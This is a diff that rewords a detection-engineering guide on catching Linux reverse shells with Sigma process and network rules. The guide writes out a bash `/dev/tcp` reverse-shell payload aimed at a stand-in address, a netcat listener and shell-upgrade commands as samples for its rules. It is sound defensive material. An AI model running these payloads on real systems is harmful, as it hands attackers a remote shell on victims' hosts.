@@ -17,13 +17,13 @@ attack: ["T1059.004", "T1059.006"]
 
 ## Shell redirection leaves no process
 
-A web shell or a command injection bug gives an attacker one command at a time. The first thing they run is a reverse shell back to a listener such as `nc -lvnp 443` on 203.0.113.10. The classic payload is `bash -i >& /dev/tcp/203.0.113.10/443 0>&1`, and `/dev/tcp` isn't a file at all. Bash itself opens the socket when it sees that path in a redirection. Bash starts no process with `/dev/tcp` in its arguments when someone types the line into an interactive shell.
+Bash starts no process with `/dev/tcp` in its arguments when someone types a reverse shell into an interactive shell. The classic payload is `bash -i >& /dev/tcp/203.0.113.10/443 0>&1`, and `/dev/tcp` isn't a file at all. Bash itself opens the socket when it sees that path in a redirection. A web shell or a command injection bug gives an attacker one command at a time, so a shell back to a listener such as `nc -lvnp 443` is the first thing they run.
 
-The process rule only sees the payload when something wraps it. Most exploits do. A web shell runs `sh -c "bash -c 'bash -i >& /dev/tcp/...'"`, a cron entry runs it through `/bin/sh -c`. That wrapper's command line is what Sysmon for Linux, auditd `execve` and Elastic Defend record. The network rule further down catches the unwrapped case. Deploy the two together.
+The process rule only sees the payload when something wraps it, which most exploits do. A web shell runs `sh -c "bash -c 'bash -i >& /dev/tcp/...'"`, a cron entry runs it through `/bin/sh -c`, and that wrapper's command line is what Sysmon for Linux, auditd `execve` and Elastic Defend record. The network rule further down catches the unwrapped case. Deploy the two together.
 
 ## Matching the command line
 
-The rule below combines the logic of three SigmaHQ rules: [Suspicious Reverse Shell Command Line](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/lnx_shell_susp_rev_shells.yml), [Potential Netcat Reverse Shell Execution](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_netcat_reverse_shell.yml) and [Python Reverse Shell Execution Via PTY And Socket Modules](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_python_reverse_shell.yml). Each was written against a known payload, and the test events come from an attacker who varies theirs.
+Each selection below was written against a known payload, and the test events come from an attacker who varies theirs. The rule combines the logic of three SigmaHQ rules: [Suspicious Reverse Shell Command Line](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/lnx_shell_susp_rev_shells.yml), [Potential Netcat Reverse Shell Execution](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_netcat_reverse_shell.yml) and [Python Reverse Shell Execution Via PTY And Socket Modules](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_python_reverse_shell.yml).
 
 ```sigma live exercise focus="6-25"
 title: Reverse shell command line
@@ -72,7 +72,7 @@ Four of the attacker's six commands get through. Before reading on, try to rewri
 ## The fixed process rule
 
 > [!SUCCESS]- Show the answer
-> Every `/dev/tcp` shell needs the path plus a redirection that ties the socket to the shell's input, which is `0>&1`, a `<&` read, or `exec` with a file descriptor. The Docker health check has the path but none of those. It stays quiet. A health check that opens `exec 3<>/dev/tcp/` to send an HTTP request does match, so filter it by its full command line. The Python payloads all import `socket` and call `connect`, then hand the socket to a shell through `pty`, `dup2` or `subprocess`. The fixed rule requires the first two and any one of the last three. socat only becomes a shell when it runs `exec:` or `system:`.
+> Every `/dev/tcp` shell needs the path plus a redirection that ties the socket to the shell's input, which is `0>&1`, a `<&` read, or `exec` with a file descriptor. The Docker health check has the path but none of those. It stays quiet. A health check that opens `exec 3<>/dev/tcp/` to send an HTTP request does match. Filter it by its full command line. The Python payloads all import `socket` and call `connect`, then hand the socket to a shell through `pty`, `dup2` or `subprocess`. The fixed rule requires the first two and any one of the last three. socat only becomes a shell when it runs `exec:` or `system:`.
 
 ```sigma live focus="7-57"
 title: Reverse shell command line
@@ -154,7 +154,7 @@ level: high
 ]
 ```
 
-The last group looks at the shell from the other end. PHP and Python payloads open the socket in the interpreter and then start `sh -i` or `bash -i` with the socket as its input. The attacker can obfuscate the payload text any way they like. The child is still an interactive shell whose parent is an interpreter or a network tool. A Perl one-liner that ends in `exec` escapes this group unless it forks first, because the shell replaces the Perl process and keeps Perl's parent. A web server's PHP process has no reason to start an interactive shell, and neither has `socat` outside a few admin scripts.
+The `selection_interactive` group matches the shell process instead of the payload. The attacker can obfuscate the payload text any way they like. PHP and Python payloads open the socket in the interpreter and then start `sh -i` or `bash -i` with the socket as its input. The child is still an interactive shell, and its parent is an interpreter or a network tool. A Perl one-liner that ends in `exec` escapes this group unless it forks first. The shell replaces the Perl process and keeps Perl's parent. A web server's PHP process has no reason to start an interactive shell, and neither has `socat` outside a few admin scripts.
 
 The OpenBSD netcat that Ubuntu ships has no `-e`, so attackers on Ubuntu pipe a named pipe through it instead:
 
@@ -169,7 +169,7 @@ Neither rule on this page sees that one, because `nc` holds the socket and has n
 
 ## Shells that open sockets
 
-SigmaHQ's [Linux Reverse Shell Indicator](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/network_connection/net_connection_lnx_back_connect_shell_dev.yml) takes the other approach and alerts when bash opens any connection that isn't to localhost. It needs no knowledge of the payload, so typed redirections, encoded payloads and future variants all match. The rule below adds `ksh`, since ksh93 supports `/dev/tcp` as well, and `zsh`, whose `ztcp` module opens sockets. `dash`, the `/bin/sh` on Debian and Ubuntu, has no `/dev/tcp`. It can stay out.
+Alerting on the connection a shell opens needs no knowledge of the payload. Typed redirections, encoded payloads and future variants all match. SigmaHQ's [Linux Reverse Shell Indicator](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/network_connection/net_connection_lnx_back_connect_shell_dev.yml) does this for bash and any connection that isn't to localhost. The rule below adds `ksh`, since ksh93 supports `/dev/tcp` as well, and `zsh`, whose `ztcp` module opens sockets. `dash`, the `/bin/sh` on Debian and Ubuntu, has no `/dev/tcp`. It can stay out.
 
 ```sigma live focus="7-15"
 title: Shell opened a network connection
@@ -214,21 +214,21 @@ filter:
   condition: not selection
 ```
 
-The filter names one destination and one port, so an attacker who gets into the same container and calls home still alerts. A command-line filter can't work here, because a network event carries no command line in Sysmon for Linux. Filtering on the process name alone would hide every bash reverse shell on the host.
+The filter names one destination and one port. An attacker who gets into the same container and calls home still alerts. A command-line filter can't work here. In Sysmon for Linux, a network event carries no command line. Filtering on the process name alone would hide every bash reverse shell on the host.
 
 ## Severity and tuning
 
-Both rules belong at high, with the network rule paging from internet-facing hosts. A shell on a web server has no innocent reason to talk to an address outside the organisation's own ranges. Developer workstations are the exception, since people use `/dev/tcp` for quick port checks. Scope the network rule to servers with a host group in the [filter file](/docs/filtering) rather than lowering its level.
+The process and network rules belong at high, with the network rule paging from internet-facing hosts. A shell on a web server has no innocent reason to talk to an address outside the organisation's own ranges. Developer workstations are the exception. People there use `/dev/tcp` for quick port checks. Scope the network rule to servers with a host group in the [filter file](/docs/filtering) rather than lowering its level.
 
 ## Hunting tips
 
-The first thing most operators do with a raw shell is upgrade it to a TTY, so `su`, `sudo` and editors work. The usual commands are `python3 -c 'import pty; pty.spawn("/bin/sh")'` and `/usr/bin/script -qc /bin/bash /dev/null`, followed by `stty raw -echo` on their side. The upgrade starts a new process even when the payload was typed into an existing shell, which gives you a process event for the case the command-line rule misses. SigmaHQ's Python Spawning Pretty TTY rule catches the Python form, and Interactive Bash Suspicious Children catches it under `bash -i`.
+Upgrading a raw shell to a TTY starts a new process even when the payload was typed into an existing shell. It's the first thing most operators do, so `su`, `sudo` and editors work, and it gives you a process event for the case the command-line rule misses. The usual commands are `python3 -c 'import pty; pty.spawn("/bin/sh")'` and `/usr/bin/script -qc /bin/bash /dev/null`, followed by `stty raw -echo` on their side. SigmaHQ's Python Spawning Pretty TTY rule catches the Python form, and Interactive Bash Suspicious Children catches it under `bash -i`.
 
-Relay tools take the attacker's address out of the picture. Microsoft's November 2026 write-up on GSocket describes web server intrusions where `gs-netcat` and the operator both connect outbound to the public Global Socket relay network. In Microsoft's words, there is "no threat actor-owned IP address or domain to block". The shell's parent is `gs-netcat`, which holds the relay connection, so expect the network rule above to stay quiet. Hunt for `gs-netcat` process names (Microsoft also saw it run as `systemd-remount-d`), staging under `/dev/shm/.gs-`, and connections to `gsocket.io`. Add `/gs-netcat` to `selection_interactive_parent` once you know the binary names on your hosts.
+Relay tools such as GSocket hide the attacker's address. Both `gs-netcat` and the operator both connect outbound to the public Global Socket relay network. Microsoft's November 2026 write-up describes web server intrusions that use it. In Microsoft's words, there is "no threat actor-owned IP address or domain to block". The shell's parent is `gs-netcat`, which holds the relay connection, so expect the network rule above to stay quiet. Hunt for `gs-netcat` process names (Microsoft also saw it run as `systemd-remount-d`), staging under `/dev/shm/.gs-`, and connections to `gsocket.io`. Add `/gs-netcat` to `selection_interactive_parent` once you know the binary names on your hosts.
 
 ## Prevention and testing
 
-Most servers have a short list of addresses they need to reach. Allow those and drop the rest of the outbound traffic, and a reverse shell has nowhere to connect.
+An outbound allowlist on your servers leaves a reverse shell with nowhere to connect. Most servers have a short list of addresses they need to reach. Allow those and drop the rest.
 
 <Cards>
 <Card href="/docs/deeper/egress">The system tools that still reach out.</Card>
